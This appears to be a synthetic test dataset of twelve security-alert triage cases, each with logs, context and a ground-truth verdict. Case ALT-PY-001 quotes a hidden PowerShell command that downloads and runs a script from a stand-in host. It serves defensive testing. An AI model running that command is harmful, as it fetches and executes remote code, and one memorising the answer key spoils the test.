@@ -1,0 +1,593 @@
+{
+  "version": 1,
+  "cases": [
+    {
+      "alert": {
+        "id": "ALT-PY-001",
+        "title": "终端执行可疑 PowerShell 下载链",
+        "description": "WINWORD.EXE 启动隐藏 PowerShell，连接恶意域名并创建自启动项。",
+        "severity": "critical",
+        "source": "EDR",
+        "kind": "endpoint",
+        "rule": "Suspicious PowerShell Download and Execution",
+        "business_context": "财务终端承载预算和付款审批资料。",
+        "tags": ["执行", "PowerShell", "持久化"],
+        "entity": {"user": "lin.chen", "host": "FIN-WS-023", "ip": "10.20.14.23"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-001-01",
+          "timestamp": "2026-11-07T01:12:08Z",
+          "source": "EDR",
+          "message": "WINWORD.EXE 启动隐藏 PowerShell 并下载远程脚本",
+          "details": {"signals": ["suspicious_process_chain", "persistence"]},
+          "raw": "WINWORD.EXE -> powershell.exe -w hidden -c IEX DownloadString(https://cdn-metrics.example/a)"
+        },
+        {
+          "id": "EV-PY-001-02",
+          "timestamp": "2026-11-07T01:12:13Z",
+          "source": "Firewall",
+          "message": "powershell.exe 连接外部恶意地址",
+          "details": {"destination": "192.0.2.42"},
+          "raw": "dst=192.0.2.42:443 process=powershell.exe"
+        }
+      ],
+      "asset": {
+        "hostname": "FIN-WS-023",
+        "owner": "Finance",
+        "criticality": "high",
+        "sensitive_data": ["预算", "付款审批"],
+        "signals": ["sensitive_asset"]
+      },
+      "user_context": {
+        "display_name": "林晨",
+        "department": "Finance",
+        "privileged": false,
+        "mfa_enabled": true
+      },
+      "intel": [
+        {
+          "value": "192.0.2.42",
+          "type": "ip",
+          "reputation": "malicious",
+          "confidence": 0.98,
+          "labels": ["C2", "PowerShell stager"],
+          "summary": "关联多个恶意 PowerShell 下载事件。"
+        }
+      ],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "malicious",
+        "reason": "恶意 IOC 与可疑执行链和持久化行为同时存在。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-002",
+        "title": "同一账号出现跨地区登录",
+        "description": "账号在 38 分钟内先后从新加坡和中国大陆登录，触发不可能旅行规则。",
+        "severity": "medium",
+        "source": "Identity",
+        "kind": "identity",
+        "rule": "Impossible Travel",
+        "business_context": "研发普通账号，无生产特权。",
+        "tags": ["身份", "VPN", "MFA"],
+        "entity": {"user": "zhao.min", "host": "SSO", "ip": "198.51.100.44"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-002-01",
+          "timestamp": "2026-11-07T00:14:04Z",
+          "source": "Identity",
+          "message": "通过公司新加坡 VPN 出口完成 MFA 登录",
+          "details": {"signals": ["mfa_success", "corporate_vpn"], "device_id": "DEV-7E83"},
+          "raw": "vpn=vpn-ap-sg.corp.example mfa=ok device=DEV-7E83 geo=SG"
+        },
+        {
+          "id": "EV-PY-002-02",
+          "timestamp": "2026-11-07T00:52:37Z",
+          "source": "Identity",
+          "message": "通过公司上海 VPN 出口重新连接，设备指纹一致",
+          "details": {"signals": ["mfa_success", "corporate_vpn"], "device_id": "DEV-7E83"},
+          "raw": "vpn=vpn-cn-sh.corp.example mfa=ok device=DEV-7E83 geo=CN"
+        }
+      ],
+      "asset": {
+        "hostname": "SSO",
+        "owner": "Identity Platform",
+        "criticality": "high",
+        "sensitive_data": [],
+        "signals": []
+      },
+      "user_context": {
+        "display_name": "赵敏",
+        "department": "R&D",
+        "privileged": false,
+        "mfa_enabled": true
+      },
+      "intel": [
+        {
+          "value": "198.51.100.44",
+          "type": "ip",
+          "reputation": "trusted",
+          "confidence": 0.99,
+          "labels": ["Corporate VPN"],
+          "summary": "公司受管 VPN 公共出口。"
+        }
+      ],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "benign",
+        "reason": "企业 VPN、MFA 和设备一致性解释了地理位置变化。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-003",
+        "title": "管理员账号连续失败后成功登录",
+        "description": "admin.svc 遭连续认证失败后使用旧协议成功登录，并枚举高权限组。",
+        "severity": "high",
+        "source": "Identity",
+        "kind": "identity",
+        "rule": "Password Spray Followed by Successful Authentication",
+        "business_context": "域管理服务账号可管理整个身份目录。",
+        "tags": ["凭据", "管理员", "旧协议"],
+        "entity": {"user": "admin.svc", "host": "AD-DC-01", "ip": "198.51.100.77"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-003-01",
+          "timestamp": "2026-11-07T02:09:11Z",
+          "source": "Identity",
+          "message": "管理员账号在 38 分钟内连续认证失败 18 次",
+          "details": {"signals": ["many_failures"], "failed_attempts": 18},
+          "raw": "user=admin.svc failures=18 src=198.51.100.77"
+        },
+        {
+          "id": "EV-PY-003-02",
+          "timestamp": "2026-11-07T02:46:58Z",
+          "source": "Identity",
+          "message": "管理员账号通过旧版 NTLM 认证成功，随后枚举高权限组",
+          "details": {"signals": ["successful_legacy_auth"], "mfa": false},
+          "raw": "user=admin.svc auth=success protocol=ntlm mfa=false"
+        }
+      ],
+      "asset": {
+        "hostname": "AD-DC-01",
+        "owner": "IT Infrastructure",
+        "criticality": "critical",
+        "sensitive_data": ["身份目录", "域管理配置"],
+        "signals": ["sensitive_asset"]
+      },
+      "user_context": {
+        "display_name": "域管理服务账号",
+        "department": "IT Infrastructure",
+        "privileged": true,
+        "mfa_enabled": false
+      },
+      "intel": [
+        {
+          "value": "198.51.100.77",
+          "type": "ip",
+          "reputation": "malicious",
+          "confidence": 0.93,
+          "labels": ["Anonymizer", "Password spray"],
+          "summary": "过去 24 小时对多个环境发起管理员账号喷洒。"
+        }
+      ],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "malicious",
+        "reason": "恶意来源、高频失败和旧协议成功共同构成账号接管。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-004",
+        "title": "终端向批准云盘传输 1.8 GB 数据",
+        "description": "签名备份代理向企业批准目标上传测试构建产物，DLP 未发现敏感内容。",
+        "severity": "medium",
+        "source": "DLP",
+        "kind": "data",
+        "rule": "Unusual Outbound Data Volume",
+        "business_context": "研发测试终端只保存公开测试样本。",
+        "tags": ["数据外传", "批准备份", "签名进程"],
+        "entity": {"user": "wang.lei", "host": "RD-WS-114", "ip": "10.31.8.66"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-004-01",
+          "timestamp": "2026-11-07T03:08:41Z",
+          "source": "DLP",
+          "message": "签名备份代理上传 1.8 GB 测试构建产物",
+          "details": {
+            "signals": ["approved_automation", "signed_process", "trusted_destination"],
+            "sensitive_content": false
+          },
+          "raw": "process=backup-agent.exe signed=true target=corp-backup bytes=1932735283"
+        }
+      ],
+      "asset": {
+        "hostname": "RD-WS-114",
+        "owner": "R&D",
+        "criticality": "medium",
+        "sensitive_data": [],
+        "signals": []
+      },
+      "user_context": {
+        "display_name": "王磊",
+        "department": "R&D",
+        "privileged": false,
+        "mfa_enabled": true
+      },
+      "intel": [
+        {
+          "value": "corp-backup.example-drive.example",
+          "type": "domain",
+          "reputation": "trusted",
+          "confidence": 0.99,
+          "labels": ["Approved backup"],
+          "summary": "企业批准的备份目标。"
+        }
+      ],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "benign",
+        "reason": "签名备份代理、批准任务、可信目标和 DLP 正常共同解释流量。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-005",
+        "title": "终端出现未知 PowerShell 执行链",
+        "description": "文档进程启动 PowerShell，但暂未命中恶意情报，也未观察到网络外联。",
+        "severity": "high",
+        "source": "EDR",
+        "kind": "endpoint",
+        "rule": "Suspicious Document Child Process",
+        "business_context": "研发测试终端，普通用户账号。",
+        "tags": ["文档", "PowerShell", "未知"],
+        "entity": {"user": "sun.yu", "host": "DEV-WS-092", "ip": "10.40.2.9"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-005-01",
+          "timestamp": "2026-11-07T04:10:00Z",
+          "source": "EDR",
+          "message": "WINWORD.EXE 启动 PowerShell，命令行为未知脚本",
+          "details": {"signals": ["suspicious_process_chain"]},
+          "raw": "WINWORD.EXE -> powershell.exe -file C:\\Users\\sun.yu\\Downloads\\unknown.ps1"
+        }
+      ],
+      "asset": {
+        "hostname": "DEV-WS-092",
+        "owner": "R&D",
+        "criticality": "medium",
+        "sensitive_data": [],
+        "signals": []
+      },
+      "user_context": {
+        "display_name": "孙宇",
+        "department": "R&D",
+        "privileged": false,
+        "mfa_enabled": true
+      },
+      "intel": [],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "suspicious",
+        "reason": "行为可疑，但缺乏 IOC、文件和网络证据，不能确认恶意或关闭。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-006",
+        "title": "账号出现无法解释的跨境登录",
+        "description": "账号从陌生网络完成 MFA 登录，来源不属于企业 VPN。",
+        "severity": "medium",
+        "source": "Identity",
+        "kind": "identity",
+        "rule": "Impossible Travel",
+        "business_context": "财务普通账号。",
+        "tags": ["身份", "跨境", "未知网络"],
+        "entity": {"user": "qian.li", "host": "SSO", "ip": "203.0.113.88"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-006-01",
+          "timestamp": "2026-11-07T05:20:00Z",
+          "source": "Identity",
+          "message": "陌生网络完成 MFA 登录，来源不属于企业 VPN",
+          "details": {"signals": ["impossible_travel", "mfa_success"], "device_id": "NEW-DEVICE"},
+          "raw": "src=203.0.113.88 mfa=ok vpn=false device=NEW-DEVICE"
+        }
+      ],
+      "asset": {
+        "hostname": "SSO",
+        "owner": "Identity Platform",
+        "criticality": "high",
+        "sensitive_data": [],
+        "signals": []
+      },
+      "user_context": {
+        "display_name": "李倩",
+        "department": "Finance",
+        "privileged": false,
+        "mfa_enabled": true
+      },
+      "intel": [],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "suspicious",
+        "reason": "跨境和陌生设备可疑，但 MFA 成功且无恶意情报，需要验证用户。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-007",
+        "title": "已知恶意哈希在终端执行",
+        "description": "终端执行已知恶意文件哈希，并创建服务实现持久化。",
+        "severity": "critical",
+        "source": "EDR",
+        "kind": "endpoint",
+        "rule": "Known Malicious Hash Execution",
+        "business_context": "生产运维跳板机。",
+        "tags": ["恶意哈希", "持久化", "服务"],
+        "entity": {"user": "ops.zhang", "host": "OPS-JUMP-01", "ip": "10.50.0.12"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-007-01",
+          "timestamp": "2026-11-07T06:01:00Z",
+          "source": "EDR",
+          "message": "执行已知恶意哈希并创建持久化服务",
+          "details": {"signals": ["malicious_hash", "persistence"]},
+          "raw": "sha256=be20...6d7d process=svc.exe service=OfficeCache"
+        }
+      ],
+      "asset": {
+        "hostname": "OPS-JUMP-01",
+        "owner": "Production Ops",
+        "criticality": "critical",
+        "sensitive_data": ["生产凭据"],
+        "signals": ["sensitive_asset"]
+      },
+      "user_context": {
+        "display_name": "张超",
+        "department": "Ops",
+        "privileged": true,
+        "mfa_enabled": true
+      },
+      "intel": [
+        {
+          "value": "be20a45ef985a4d2d8c387bb62df0c2e9f8c1952a37fbb27a09e726341d26d7d",
+          "type": "sha256",
+          "reputation": "malicious",
+          "confidence": 0.99,
+          "labels": ["Malware"],
+          "summary": "已知恶意载荷。"
+        }
+      ],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "malicious",
+        "reason": "已知恶意哈希和持久化行为形成直接攻击证据。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-008",
+        "title": "终端向未知云盘传输敏感文件",
+        "description": "未签名进程向未知云盘上传包含客户数据的压缩包。",
+        "severity": "high",
+        "source": "DLP",
+        "kind": "data",
+        "rule": "Sensitive Data Upload",
+        "business_context": "客服终端包含客户数据。",
+        "tags": ["敏感数据", "未知云盘", "DLP"],
+        "entity": {"user": "service.liu", "host": "CS-WS-031", "ip": "10.62.1.31"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-008-01",
+          "timestamp": "2026-11-07T07:12:00Z",
+          "source": "DLP",
+          "message": "未签名进程向未知云盘上传客户数据压缩包",
+          "details": {"signals": ["sensitive_data_transfer"], "sensitive_content": true},
+          "raw": "process=7z.exe target=unknown-drive.example classification=customer-data"
+        }
+      ],
+      "asset": {
+        "hostname": "CS-WS-031",
+        "owner": "Customer Service",
+        "criticality": "high",
+        "sensitive_data": ["客户资料"],
+        "signals": ["sensitive_asset"]
+      },
+      "user_context": {
+        "display_name": "刘洋",
+        "department": "Customer Service",
+        "privileged": false,
+        "mfa_enabled": true
+      },
+      "intel": [],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "suspicious",
+        "reason": "敏感数据外传风险明确，但目标情报未知，需要立即人工调查。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-009",
+        "title": "批准的签名运维脚本连接内部服务",
+        "description": "签名运维脚本按批准工单连接公司内部配置服务。",
+        "severity": "medium",
+        "source": "EDR",
+        "kind": "endpoint",
+        "rule": "Administrative Automation",
+        "business_context": "标准补丁部署。",
+        "tags": ["批准自动化", "签名", "内部服务"],
+        "entity": {"user": "deploy.bot", "host": "OPS-WS-044", "ip": "10.50.4.44"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-009-01",
+          "timestamp": "2026-11-07T08:05:00Z",
+          "source": "EDR",
+          "message": "签名运维脚本执行批准的补丁部署",
+          "details": {"signals": ["approved_automation", "signed_process", "trusted_destination"]},
+          "raw": "process=patch-agent.exe signed=true ticket=CHG-2026-1107 target=intranet"
+        }
+      ],
+      "asset": {
+        "hostname": "OPS-WS-044",
+        "owner": "IT Operations",
+        "criticality": "medium",
+        "sensitive_data": [],
+        "signals": []
+      },
+      "user_context": {
+        "display_name": "部署机器人",
+        "department": "IT Operations",
+        "privileged": true,
+        "mfa_enabled": false
+      },
+      "intel": [],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "benign",
+        "reason": "签名工具、批准工单和内部可信目标共同解释活动。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-010",
+        "title": "外部来源持续尝试登录普通账号",
+        "description": "单一外部来源在 20 分钟内制造 25 次失败登录，但尚未成功。",
+        "severity": "high",
+        "source": "Identity",
+        "kind": "identity",
+        "rule": "Password Spray",
+        "business_context": "普通研发账号，MFA 开启。",
+        "tags": ["密码喷洒", "认证失败"],
+        "entity": {"user": "dev.wu", "host": "SSO", "ip": "192.0.2.55"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-010-01",
+          "timestamp": "2026-11-07T09:16:00Z",
+          "source": "Identity",
+          "message": "25 次连续认证失败，未出现成功登录",
+          "details": {"signals": ["many_failures"], "failed_attempts": 25},
+          "raw": "user=dev.wu failures=25 success=false"
+        }
+      ],
+      "asset": {
+        "hostname": "SSO",
+        "owner": "Identity Platform",
+        "criticality": "medium",
+        "sensitive_data": [],
+        "signals": []
+      },
+      "user_context": {
+        "display_name": "吴杰",
+        "department": "R&D",
+        "privileged": false,
+        "mfa_enabled": true
+      },
+      "intel": [],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "suspicious",
+        "reason": "存在攻击尝试但没有成功认证，仍需升级验证和来源控制。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-011",
+        "title": "终端周期性连接罕见域名",
+        "description": "终端每 60 秒连接同一罕见域名，流量很小且无恶意情报。",
+        "severity": "high",
+        "source": "DNS",
+        "kind": "endpoint",
+        "rule": "Periodic DNS Beacon",
+        "business_context": "研发普通终端。",
+        "tags": ["DNS", "周期性", "外联"],
+        "entity": {"user": "he.xu", "host": "RD-WS-211", "ip": "10.31.9.21"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-011-01",
+          "timestamp": "2026-11-07T10:00:00Z",
+          "source": "DNS",
+          "message": "过去一小时每 60 秒查询一次罕见域名，连接长度稳定",
+          "details": {"signals": ["periodic_beaconing"], "interval_seconds": 60},
+          "raw": "queries=60 interval=60s bytes=small domain=telemetry-sync.example"
+        }
+      ],
+      "asset": {
+        "hostname": "RD-WS-211",
+        "owner": "R&D",
+        "criticality": "medium",
+        "sensitive_data": [],
+        "signals": []
+      },
+      "user_context": {
+        "display_name": "徐何",
+        "department": "R&D",
+        "privileged": false,
+        "mfa_enabled": true
+      },
+      "intel": [],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "suspicious",
+        "reason": "周期性外联符合 Beacon 特征，但缺少恶意情报，需要进一步确认。"
+      }
+    },
+    {
+      "alert": {
+        "id": "ALT-PY-012",
+        "title": "内部扫描器执行周期任务",
+        "description": "批准的内部漏洞扫描器执行计划任务，连接资产清单中的内部网段。",
+        "severity": "medium",
+        "source": "NDR",
+        "kind": "data",
+        "rule": "Internal Scanning",
+        "business_context": "每周例行的授权漏洞扫描。",
+        "tags": ["批准扫描", "内部目标", "签名"],
+        "entity": {"user": "scanner.svc", "host": "SEC-SCAN-01", "ip": "10.70.0.10"}
+      },
+      "events": [
+        {
+          "id": "EV-PY-012-01",
+          "timestamp": "2026-11-07T11:00:00Z",
+          "source": "NDR",
+          "message": "签名扫描器连接资产清单内网段",
+          "details": {"signals": ["approved_automation", "signed_process", "trusted_destination"]},
+          "raw": "process=scanner.exe signed=true target=10.70.0.0/24 ticket=SCAN-1107"
+        }
+      ],
+      "asset": {
+        "hostname": "SEC-SCAN-01",
+        "owner": "Security Engineering",
+        "criticality": "medium",
+        "sensitive_data": [],
+        "signals": []
+      },
+      "user_context": {
+        "display_name": "扫描服务账号",
+        "department": "Security",
+        "privileged": true,
+        "mfa_enabled": false
+      },
+      "intel": [],
+      "related_alerts": [],
+      "ground_truth": {
+        "verdict": "benign",
+        "reason": "签名扫描器、批准任务和内部可信目标共同解释活动。"
+      }
+    }
+  ]
+}
